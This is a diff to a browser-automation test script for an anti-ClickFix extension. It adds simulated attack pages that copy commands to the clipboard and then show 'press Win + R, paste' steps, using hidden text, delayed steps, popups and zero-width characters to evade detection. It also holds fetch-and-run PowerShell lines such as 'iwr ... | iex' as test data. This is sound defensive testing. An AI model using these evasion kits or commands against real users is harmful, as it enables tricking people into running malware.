@@ -20,6 +20,7 @@ import json
 import shutil
 import sys
 import tempfile
+import time
 from pathlib import Path
 
 from playwright.sync_api import sync_playwright
@@ -189,6 +190,45 @@ KITS.update({
                                f" 'popup'); w.navigator.clipboard.writeText({json.dumps(COMMAND)})"
                                f".finally(() => setTimeout(() => w.close(), 300)); {SHOW} }};"),
 })
+# Round 6 (follow-up): hidden "about the trick" words, steps that appear long
+# after the copy, popup tabs that copy while the opener shows the steps, and
+# invisible letters around or inside the command.
+LATE = "<div id=late></div>"
+
+
+def zw(command, pad, middle=False):
+    return json.dumps(command.replace("iwr", "i" + pad + "wr") if middle else pad + command)
+
+
+KITS.update({
+    "hidden article words off screen": page(SHOWN_STEPS + BUTTON + "<div style='position:absolute;left:-9999px'>"
+                                            "ClickFix guide for researchers</div>", TOP_COPY),
+    "hidden article words tiny": page(SHOWN_STEPS + BUTTON + "<span style='font-size:1px;color:#fff'>clickfix"
+                                      " scammers</span>", TOP_COPY),
+    "steps appear six seconds later": page(LATE + BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText("
+                                           f"{json.dumps(COMMAND)}); setTimeout(() => late.innerHTML ="
+                                           f" {json.dumps(SHOWN_STEPS)}, 6000); }};"),
+    "steps frame added six seconds later": page(BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText("
+                                                f"{json.dumps(COMMAND)}); setTimeout(() => {{ const f ="
+                                                " document.createElement('iframe'); f.src = 'https://steps.other.example/';"
+                                                " f.style = 'width:600px;height:300px;border:0'; document.body.append(f);"
+                                                " }, 6000); };"),
+    "popup tab without opener copies": page(SHOWN_STEPS + BUTTON, "go.onclick = () => window.open('/copy', '_blank',"
+                                            " 'noopener');"),
+    "popup tab on another site copies": page(SHOWN_STEPS + BUTTON, "go.onclick = () => window.open("
+                                             "'https://copier.other2.example/auto', '_blank');"),
+    "blank popup sent to the site copies": page(SHOWN_STEPS + BUTTON, "go.onclick = () => { const w = window.open("
+                                                "'about:blank', '_blank'); w.location = '/copy'; };"),
+    "zero-width spaces before": page(SHOWN_STEPS + BUTTON, f"go.onclick = () => navigator.clipboard.writeText("
+                                     f"{zw(COMMAND, chr(0x200b) * 5000)});"),
+    "zero-width spaces inside a word": page(SHOWN_STEPS + BUTTON, f"go.onclick = () => navigator.clipboard.writeText("
+                                            f"{zw(COMMAND, chr(0x200b) * 5000, middle=True)});"),
+    "soft hyphens inside a word": page(SHOWN_STEPS + BUTTON, f"go.onclick = () => navigator.clipboard.writeText("
+                                       f"{zw(COMMAND, chr(0xad) * 5, middle=True)});"),
+})
+SLOW = {"steps appear six seconds later", "steps frame added six seconds later"}
+AUTO_COPY = page("<p>Copied</p>", f"setTimeout(() => navigator.clipboard.writeText({json.dumps(COMMAND)})"
+                 ".catch(() => {}), 300);")
 # Text whose toString answers differently each time. The hook reads it once and
 # hands the browser that same string, so the command never reaches the
 # clipboard: (page, what the clipboard must hold).
@@ -214,6 +254,7 @@ NATIVE = {"writeText": "function writeText() { [native code] }",
           "items": "function get items() { [native code] }",
           "toString": "function toString() { [native code] }",
           "frameGetter": "function get contentWindow() { [native code] }"}
+TOOL = "irm https://tool.dev/install.ps1 | iex"
 DOCS = {
     "homebrew": (
         '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
@@ -236,11 +277,78 @@ DOCS = {
         "curl https://mise.run | sh",
         "<h1>mise-en-place</h1><p>Click the button to copy the install command, then open a terminal, paste it "
         "and press Enter.</p><p>If you see an error, check your PATH.</p>"),
+    "article about the trick": (
+        "iwr https://check.example/a | iex",
+        "<h1>How ClickFix works</h1><p>Scammers show a fake CAPTCHA that says: Verify you are human. Press "
+        "Windows + R, press Ctrl + V and press Enter. Never paste anything a website gives you.</p>"),
+    # A tool's install page with its own help text below the command.
+    "install page with cleanmgr help": (
+        TOOL,
+        f"<h1>Install the tool</h1><pre>{TOOL}</pre><h2>Troubleshooting</h2><p>Something went wrong? Press Win + R,"
+        " type cleanmgr and press Enter to free some space, then try again.</p>"),
+    "install page with failed to load help": (
+        TOOL,
+        f"<h1>Install the tool</h1><pre>{TOOL}</pre><p>The installer failed to load? Press Win + R, type %temp%,"
+        " press OK and delete the files in that folder, then paste the command again and press Enter.</p>"),
     "helpdesk": (
         "cmd /c ipconfig /flushdns && ipconfig /renew",
         "<h1>Fix: websites won't load</h1><p>Something went wrong with your network settings. Click Copy, then "
         "press Windows + R, press Ctrl + V and press Enter.</p>"),
 }
+
+
+# A single-page docs site: the person copies the install command it shows, then
+# the site swaps in a help page that says "press Win + R" without a reload.
+HELP = ("<h1>Clear temp files</h1><p>Something went wrong with the update? Press Win + R, paste %temp% and press"
+        " Enter, then delete the files.</p>")
+SPA_DOCS = {
+    f"in-place help page after {delay // 1000} s": page(
+        f"<div id=app><h1>Install</h1><pre>{TOOL}</pre><button id=go>Copy</button></div>",
+        f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(TOOL)}); setTimeout(() => {{"
+        f" app.innerHTML = {json.dumps(HELP)}; history.pushState(null, '', '/kb'); }}, {delay}); }};")
+    for delay in (3000, 10000)
+}
+
+
+# Steps that appear while the page keeps changing (a spinner every 200 ms), and
+# a frame from another site that changes in place: each must warn within
+# about 3 s of the steps showing. (name: page, seconds from click to steps)
+FIX_STEPS = ("<h1>Something went wrong</h1><p>The page failed to display. To fix it: press Win + R, press Ctrl + V,"
+             " press Enter.</p>")
+SPINNER = "let n = 0; setInterval(() => { spin.textContent = 'Verifying' + '.'.repeat(n++ % 4); }, 200);"
+
+
+def late_steps(ms, spin=True):
+    return page("<p id=spin>Verifying</p><div id=late></div>" + BUTTON,
+                (SPINNER if spin else "") + f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(COMMAND)});"
+                f" setTimeout(() => {{ late.innerHTML = {json.dumps(SHOWN_STEPS)}; }}, {ms}); }};")
+
+
+def flash(then):
+    return page("<pre id=c></pre><div id=late></div>" + BUTTON,
+                f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(COMMAND)}); c.textContent ="
+                f" {json.dumps(COMMAND)}; setTimeout(() => {{ c.textContent = ''; late.innerHTML = {json.dumps(then)};"
+                " }, 700); };")
+
+
+LATE_KITS = {
+    "steps at 3 s, no spinner": (late_steps(3000, spin=False), 3),
+    "spinner, steps at 3.5 s": (late_steps(3500), 3.5),
+    "spinner, steps at 7.8 s": (late_steps(7800), 7.8),
+    "spinner, steps at 16 s": (late_steps(16000), 16),
+    "spinner, steps at 32.5 s": (late_steps(32500), 32.5),
+    "no spinner, steps at 15.5 s": (late_steps(15500, spin=False), 15.5),
+    "another site's frame changes in place": (
+        page("<iframe src='https://inplace.other.example/' style='width:600px;height:300px;border:0'></iframe>"
+             + BUTTON, TOP_COPY), 4.5),
+    "command flashed, then a human check": (flash(SHOWN_STEPS), 0.7),
+    "hidden command, then a fix-an-error page": (
+        page("<div id=late></div>" + BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText("
+             f"{json.dumps(COMMAND)}); setTimeout(() => {{ late.innerHTML = {json.dumps(FIX_STEPS)}; }}, 700); }};"),
+        0.7),
+}
+IN_PLACE_FRAME = page("<p>Loading check...</p>", f"setTimeout(() => {{ document.body.innerHTML ="
+                      f" {json.dumps(SHOWN_STEPS)}; }}, 4500);")
 
 
 def docs_page(command, body):
@@ -302,9 +410,21 @@ def main():
         ctx.route("https://frame.example/**", serve(FRAME))
         ctx.route("https://steps.other.example/**", serve(page(SHOWN_STEPS)))
         ctx.route("https://copier.other2.example/**", serve(page(BUTTON, TOP_COPY)))
+        ctx.route("https://copier.other2.example/auto", serve(AUTO_COPY))
+        for name in KITS:
+            host = f"{name.replace(' ', '-').lower()}.kit.example"
+            ctx.route(f"https://{host}/copy", serve(AUTO_COPY))
+            ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin=f"https://{host}")
+        ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://copier.other2.example")
         ctx.route("https://beforeunload.kit.example/**", serve(BEFOREUNLOAD))
         for name, (command, body) in DOCS.items():
             ctx.route(f"https://{name.replace(' ', '-')}.docs.example/**", serve(docs_page(command, body)))
+        for name, html in SPA_DOCS.items():
+            ctx.route(f"https://{name.replace(' ', '-')}.docs.example/**", serve(html))
+        for name, (html, _) in LATE_KITS.items():
+            ctx.route(f"https://{name.replace(' ', '-').replace(',', '').replace('.', '-').lower()}.late.example/**",
+                      serve(html))
+        ctx.route("https://inplace.other.example/**", serve(IN_PLACE_FRAME))
 
         def registered():
             return sw.evaluate("chrome.scripting.getRegisteredContentScripts().then(s => s.map(x => x.id))")
@@ -329,7 +449,9 @@ def main():
                 ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://copier.other2.example")
                 tab.wait_for_timeout(800)
                 tab.frame_locator("#box").locator("#go").click()
-            else:
+            elif not tab.url.startswith(warning):
+                # Decoys that are remote commands themselves can already have
+                # warned once the steps appeared, before any click.
                 tab.click("#go")
             try:
                 tab.wait_for_url(f"{warning}*", timeout=wait)
@@ -343,7 +465,8 @@ def main():
 
         for name in KITS:
             url = f"https://{name.replace(' ', '-').lower()}.kit.example/"
-            tab, warned = visit(url, click_frame=name in ("cross-site frame", "copier frame and steps frame"))
+            tab, warned = visit(url, click_frame=name in ("cross-site frame", "copier frame and steps frame"),
+                                wait=14000 if name in SLOW else 5500)
             check(warned, f"kit warns on CatPhish's own page: {name}")
             if name == "writeText":
                 check(tab.locator("#site").inner_text() == "The page was on writetext.kit.example",
@@ -366,6 +489,8 @@ def main():
                 check(set(seen["events"]) == {"catphish-guard-ask"},
                       f"the page only saw its own test event, never a copy: {seen['events']}")
             tab.close()
+            for extra in ctx.pages[1:]:   # popups the kit opened
+                extra.close()
 
         for name, (html, expected) in CHANGING.items():
             host = f"{name.replace(' ', '-')}.kit.example"
@@ -378,6 +503,16 @@ def main():
         for name in DOCS:
             tab, warned = visit(f"https://{name.replace(' ', '-')}.docs.example/")
             check(not warned, f"docs stay silent: {name}")
+            tab.close()
+        for name in SPA_DOCS:
+            tab, warned = visit(f"https://{name.replace(' ', '-')}.docs.example/", wait=16000)
+            check(not warned, f"docs stay silent: {name}")
+            tab.close()
+        for name, (_, delay) in LATE_KITS.items():
+            host = f"{name.replace(' ', '-').replace(',', '').replace('.', '-').lower()}.late.example"
+            started = time.monotonic()
+            tab, warned = visit(f"https://{host}/", wait=int((delay + 3) * 1000))
+            check(warned, f"late steps warn within 3 s of showing ({time.monotonic() - started - delay:.1f} s): {name}")
             tab.close()
 
         # A "Leave site?" dialog holds the tab, so the warning opens next to it.
